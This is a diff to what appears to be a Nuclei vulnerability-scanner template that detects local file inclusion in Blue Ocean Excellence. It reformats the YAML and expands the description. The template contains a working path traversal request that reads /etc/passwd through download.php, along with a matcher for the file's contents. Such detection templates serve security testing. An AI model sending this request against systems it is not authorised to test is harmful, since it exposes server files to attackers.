@@ -4,9 +4,9 @@ info:
   name: Blue Ocean Excellence - Local File Inclusion
   author: pikpikcu
   severity: high
-  description: Blue Ocean Excellence is vulnerable to local file inclusion.
+  description: The Blue Ocean Excellence application has a vulnerability that could allow unauthorized access to files on the server. This could expose sensitive data, such as configuration details or user information, to attackers. The IT team or application developers should investigate and apply a security patch or configuration update.
   reference:
-    - https://blog.csdn.net/qq_41901122/article/details/116786883
+  - https://blog.csdn.net/qq_41901122/article/details/116786883
   classification:
     cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
     cvss-score: 7.5
@@ -16,17 +16,17 @@ info:
   tags: blue-ocean,lfi,vuln
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}/download.php?file=../../../../../etc/passwd"
+- method: GET
+  path:
+  - "{{BaseURL}}/download.php?file=../../../../../etc/passwd"
 
-    matchers-condition: and
-    matchers:
-      - type: regex
-        regex:
-          - "toor:[x*]:0:0"
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - "toor:[x*]:0:0"
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 490a0046304402201f9969dddec298c82b8ad8906a2bd91b1bc3b551ce679ad76db4dd5ec1f70a9202200361dd126b07981e571b65c32b9977730ee1629715282a9f213b0e9e5ad02176:922c64590222798bb761d5b6d8e72950
